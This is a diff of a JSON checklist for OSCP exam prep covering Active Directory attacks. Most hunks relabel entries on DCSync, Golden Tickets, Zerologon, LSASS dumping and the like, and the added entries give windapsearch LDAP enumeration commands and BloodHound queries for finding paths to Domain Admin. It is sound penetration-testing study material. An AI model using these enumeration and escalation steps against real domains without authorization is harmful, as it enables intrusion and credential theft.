   "description": "Misconfigured certificate templates (ESC1-ESC8) allow domain escalation. Certipy automates finding and exploiting these. Increasingly common on OSCP.",
   "commands": [
@@ -23055,7 +22929,7 @@
  },
  {
   "id": "v3-ad-13",
-  "phase": "AD Set: Domain Escalation",
+  "phase": "AD Set: 8 Domain Takeover",
   "title": "Shadow Credentials",
   "description": "If you have GenericWrite on a computer or user, add shadow credentials (msDS-KeyCredentialLink) to authenticate as that account.",
   "commands": [
@@ -23154,7 +23028,7 @@
  },
  {
   "id": "v3-ad-14",
-  "phase": "AD Set: Domain Escalation",
+  "phase": "AD Set: 8 Domain Takeover",
   "title": "DCSync — dump all domain hashes",
   "description": "With DA, Enterprise Admin, or DS-Replication-Get-Changes-All, you can DCSync to extract every account's NTLM hash from the DC.",
   "commands": [
@@ -23256,7 +23130,7 @@
  },
  {
   "id": "v3-ad-15",
-  "phase": "AD Set: Domain Escalation",
+  "phase": "AD Set: 8 Domain Takeover",
   "title": "Golden & Silver Tickets",
   "description": "Golden ticket = forge any TGT using krbtgt hash (full domain access). Silver ticket = forge TGS for specific service. Useful for persistence if you lose access.",
   "commands": [
@@ -23363,7 +23237,7 @@
  },
  {
   "id": "v3-ad-15a",
-  "phase": "AD Set: Domain Escalation",
+  "phase": "AD Set: 8 Domain Takeover",
   "title": "GPP / cPassword (Group Policy Preferences)",
   "description": "Old GPP stored encrypted passwords in SYSVOL readable by all domain users. Microsoft published the AES key — any domain user can decrypt them.",
   "commands": [
@@ -23448,7 +23322,7 @@
  },
  {
   "id": "v3-ad-15b",
-  "phase": "AD Set: Domain Escalation",
+  "phase": "AD Set: 8 Domain Takeover",
   "title": "LAPS password reading",
   "description": "LAPS stores local admin passwords in AD. If you have read permissions on the LAPS attributes, you get cleartext local admin passwords.",
   "commands": [
@@ -23537,7 +23411,7 @@
  },
  {
   "id": "v3-ad-15c",
-  "phase": "AD Set: Domain Escalation",
+  "phase": "AD Set: 8 Domain Takeover",
   "title": "Resource-Based Constrained Delegation (RBCD)",
   "description": "If you can write to a computer's msDS-AllowedToActOnBehalfOfOtherIdentity, create a machine account and impersonate any user to that computer.",
   "commands": [
@@ -23645,7 +23519,7 @@
  },
  {
   "id": "v3-ad-16",
-  "phase": "AD Set: Domain Escalation",
+  "phase": "AD Set: 8 Domain Takeover",
   "title": "AD set proof capture — ALL machines",
   "description": "You need proof from EACH machine in the AD set, not just the DC. Go back and capture proof from intermediate hosts too.",
   "commands": [
@@ -23726,7 +23600,7 @@
  },
  {
   "id": "v3-adx-0",
-  "phase": "AD Set: Domain Escalation",
+  "phase": "AD Set: 8 Domain Takeover",
   "title": "Overpass-the-hash / pass-the-key",
   "description": "Convert an NTLM hash into a Kerberos TGT, then use Kerberos authentication. Useful when NTLM auth is blocked but Kerberos works, or to avoid detection.",
   "commands": [
@@ -23825,7 +23699,7 @@
  },
  {
   "id": "v3-adx-1",
-  "phase": "AD Set: Domain Escalation",
+  "phase": "AD Set: 8 Domain Takeover",
   "title": "GPO abuse for domain escalation",
   "description": "If you have GenericAll, GenericWrite, or WriteProperty on a GPO linked to a target OU, you can push a scheduled task, startup script, or user rights assignment to compromise machines in that OU.",
   "commands": [
@@ -23927,7 +23801,7 @@
  },
  {
   "id": "v3-adx-2",
-  "phase": "AD Set: Domain Escalation",
+  "phase": "AD Set: 8 Domain Takeover",
   "title": "noPac (CVE-2021-42278/42287)",
   "description": "Exploits machine account name spoofing to impersonate the DC and get a TGT as Domain Admin. Works on unpatched DCs (pre-Nov 2021). One of the easiest DA paths when available.",
   "commands": [
@@ -24023,7 +23897,7 @@
  },
  {
   "id": "v3-adx-3",
-  "phase": "AD Set: Domain Escalation",
+  "phase": "AD Set: 8 Domain Takeover",
   "title": "Zerologon (CVE-2020-1472)",
   "description": "Resets the DC machine account password to empty, allowing DCSync. DESTRUCTIVE — breaks AD replication. Only use as last resort. Always restore the password after exploitation.",
   "commands": [
@@ -24110,7 +23984,7 @@
  },
  {
   "id": "v3-adx-4",
-  "phase": "AD Set: Domain Escalation",
+  "phase": "AD Set: 8 Domain Takeover",
   "title": "PrintNightmare (CVE-2021-1675/34527)",
   "description": "If the Print Spooler service is running on a target, you can add a local admin or get RCE. Works for both local privesc and remote domain escalation.",
   "commands": [
@@ -24208,7 +24082,7 @@
  },
  {
   "id": "v3-adx-5",
-  "phase": "AD Set: Domain Escalation",
+  "phase": "AD Set: 8 Domain Takeover",
   "title": "Coercion attacks — PetitPotam & DFSCoerce",
   "description": "Force the DC (or any machine) to authenticate to your listener. Relay this auth to ADCS for a certificate, then use the cert to become DA. Extremely powerful when ADCS is present.",
   "commands": [
@@ -24312,7 +24186,7 @@
  },
  {
   "id": "v3-adx-6",
-  "phase": "AD Set: Domain Escalation",
+  "phase": "AD Set: 8 Domain Takeover",
   "title": "LSASS credential dump methods",
   "description": "Multiple ways to dump credentials from LSASS process memory. Try these on every compromised Windows host — cached domain creds, NTLM hashes, and Kerberos tickets.",
   "commands": [
@@ -24417,7 +24291,7 @@
  },
  {
   "id": "v3-adx-7",
-  "phase": "AD Set: Domain Escalation",
+  "phase": "AD Set: 8 Domain Takeover",
   "title": "Mimikatz reference commands",
   "description": "Mimikatz is the Swiss Army knife for Windows credential attacks. Run from a compromised Windows host with admin privileges. Key modules for OSCP exam scenarios.",
   "commands": [
@@ -24476,7 +24350,7 @@
  },
  {
   "id": "v3-adx-8",
-  "phase": "AD Set: Domain Escalation",
+  "phase": "AD Set: 8 Domain Takeover",
   "title": "AD persistence — Skeleton Key & DSRM",
   "description": "If you compromise the DC and want backup access during the exam, Skeleton Key lets any password work alongside the real one. DSRM gives local admin on the DC.",
   "commands": [
@@ -24568,7 +24442,7 @@
  },
  {
   "id": "v3-adx-9",
-  "phase": "AD Set: Domain Escalation",
+  "phase": "AD Set: 8 Domain Takeover",
   "title": "KrbRelayUp — local privesc via Kerberos relay",
   "description": "If LDAP signing is not enforced (common default), use KrbRelayUp for local privilege escalation on any domain-joined machine. Creates a machine account, sets RBCD, and impersonates admin.",
   "commands": [
@@ -24657,7 +24531,7 @@
  },
  {
   "id": "v3-adx-10",
-  "phase": "AD Set: Domain Escalation",
+  "phase": "AD Set: 8 Domain Takeover",
   "title": "ADCS ESC1-ESC8 deep dive",
   "description": "Active Directory Certificate Services has 8+ escalation paths. ESC1 (enrollee supplies SAN) and ESC8 (HTTP enrollment relay) are the most common. Certipy automates finding and exploiting them all.",
   "commands": [
@@ -24770,7 +24644,7 @@
  },
  {
   "id": "v3-adx-11",
-  "phase": "AD Set: Domain Escalation",
+  "phase": "AD Set: 8 Domain Takeover",
   "title": "ForceChangePassword abuse",
   "description": "If BloodHound shows a ForceChangePassword edge from your user to a target, you can reset their password without knowing the current one. Immediate lateral movement.",
   "commands": [
@@ -24866,6 +24740,150 @@
    "when": "BloodHound shows a ForceChangePassword edge (or GenericAll, which includes it) from a principal you control to the target user. Without that edge the reset is simply denied"
   },
   "scope": "domain"
+ },
+ {
+  "id": "v3-ade-3",
+  "phase": "Reference: AD Enumeration Tooling",
+  "env": "kali",
+  "title": "windapsearch — alternative LDAP enumerator",
+  "objective": "Reach the same LDAP information as step 7 through a different tool, when nxc or ldapsearch is unavailable or unhelpful.",
+  "description": "Demoted from the main workflow in V4: it duplicates what step 7 already does with nxc and ldapsearch, and it is not installed on Kali by default. Kept here because its named queries are genuinely convenient.",
+  "prereqs": [
+   {
+    "text": "Credential validated (main workflow step 4)",
+    "need": "cred"
+   },
+   {
+    "text": "windapsearch installed — see below"
+   }
+  ],
+  "install": "Not in stock Kali. Install before the exam: sudo apt install -y python3-ldap python3-dnspython && git clone https://github.com/ropnop/windapsearch ~/tools/windapsearch",
+  "commands": [
+   {
+    "cmd": "windapsearch -d domain.local --dc-ip $DC_IP -u user@domain.local -p 'password' --privileged-users",
+    "explanation": "Members of the privileged groups, resolved recursively"
+   }
+  ],
+  "expected": "A list of accounts per privileged group, or an empty result for a group with no members beyond the defaults.",
+  "interpretation": "Cross-check against step 7 rather than replacing it. Where this tool and nxc disagree, prefer reading the group object directly — that is the ground truth for current membership.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Privileged accounts enumerated and recorded."
+   },
+   {
+    "set": "na",
+    "when": "Step 7 already answered this — no need to run a third tool."
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "windapsearch -d domain.local --dc-ip $DC_IP -u user@domain.local -p 'password' --da",
+    "explanation": "Domain Admins specifically"
+   },
+   {
+    "cmd": "windapsearch -d domain.local --dc-ip $DC_IP -u user@domain.local -p 'password' --computers",
+    "explanation": "Computer accounts with OS detail"
+   },
+   {
+    "cmd": "windapsearch -d domain.local --dc-ip $DC_IP -u user@domain.local -p 'password' --unconstrained-computers",
+    "explanation": "Hosts trusted for unconstrained delegation"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "windapsearch",
+    "url": "https://github.com/ropnop/windapsearch"
+   },
+   {
+    "label": "ldapdomaindump",
+    "url": "https://github.com/dirkjanm/ldapdomaindump"
+   }
+  ],
+  "guides": [
+   {
+    "label": "AD User Enumeration Guide",
+    "url": "https://www.hackingarticles.in/active-directory-user-enumeration-a-comprehensive-guide/"
+   },
+   {
+    "title": "windapsearch not found? Use nxc",
+    "text": "'windapsearch: command not found' means it isn't installed (it's not on stock Kali). Install it with command 1 during prep, or skip it — nxc ldap covers all of it and ships with Kali: --admin-count (privileged users), --users / --groups / --computers, --trusted-for-delegation (unconstrained), --password-not-required, --dc-list. The LDAP enumeration step also has raw ldapsearch equivalents."
+   }
+  ],
+  "scope": "domain",
+  "kind": "reference"
+ },
+ {
+  "id": "v4-ad-ref-bhqueries",
+  "phase": "Reference: AD Enumeration Tooling",
+  "env": "either",
+  "title": "BloodHound queries — attack-path reference",
+  "objective": "Ask the collected graph the questions that matter, instead of clicking around it.",
+  "description": "These are Cypher queries for the BloodHound search bar. They fill with your active domain, so copy them straight out. Collection itself is main workflow step 9.",
+  "prereqs": [
+   {
+    "text": "A collected graph loaded into BloodHound (step 9)",
+    "need": "domain"
+   }
+  ],
+  "commands": [
+   {
+    "cmd": "MATCH (n:User),(m:Group {name:'DOMAIN ADMINS@DOMAIN.LOCAL'}),p=shortestPath((n)-[*1..]->(m)) RETURN p",
+    "explanation": "Shortest path from any user to Domain Admins — the headline question"
+   },
+   {
+    "cmd": "MATCH p=(u:User {owned:true})-[*1..]->(g:Group {name:'DOMAIN ADMINS@DOMAIN.LOCAL'}) RETURN p",
+    "explanation": "Paths from accounts you have marked Owned — the ones you can actually walk today"
+   }
+  ],
+  "expected": "A rendered graph, or an empty result if no such path exists from the nodes in your collection.",
+  "interpretation": "An empty path result does not prove no path exists — it proves none exists in the data you collected, which as a plain domain user is incomplete (see step 9). Re-collect after each privilege gain and ask again. Mark every account you obtain as Owned, or the owned-node queries stay empty.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "An attack path identified and recorded."
+   },
+   {
+    "set": "done_none",
+    "when": "Queries run against a current graph and no path exists yet."
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "MATCH (u:User {hasspn:true}) RETURN u.name,u.serviceprincipalnames",
+    "explanation": "Kerberoastable user accounts, per the graph"
+   },
+   {
+    "cmd": "MATCH (u:User {dontreqpreauth:true}) RETURN u.name",
+    "explanation": "AS-REP roastable accounts"
+   },
+   {
+    "cmd": "MATCH (c:Computer {unconstraineddelegation:true}) RETURN c.name",
+    "explanation": "Hosts with unconstrained delegation"
+   },
+   {
+    "cmd": "MATCH p=(u:User)-[:CanPSRemote|CanRDP]->(c:Computer) RETURN u.name,c.name",
+    "explanation": "Who can get an interactive session where — your lateral-movement map"
+   },
+   {
+    "cmd": "MATCH p=(u:User)-[:MemberOf*1..]->(g:Group)-[:GenericAll|GenericWrite|Owns|WriteDacl|WriteOwner|ForceChangePassword]->(t) RETURN p",
+    "explanation": "Abusable ACL edges reachable through group membership"
+   }
+  ],
+  "tools": [],
+  "links": [],
+  "scope": "domain",
+  "kind": "reference"
  },
  {
   "id": "v3-ref-0",
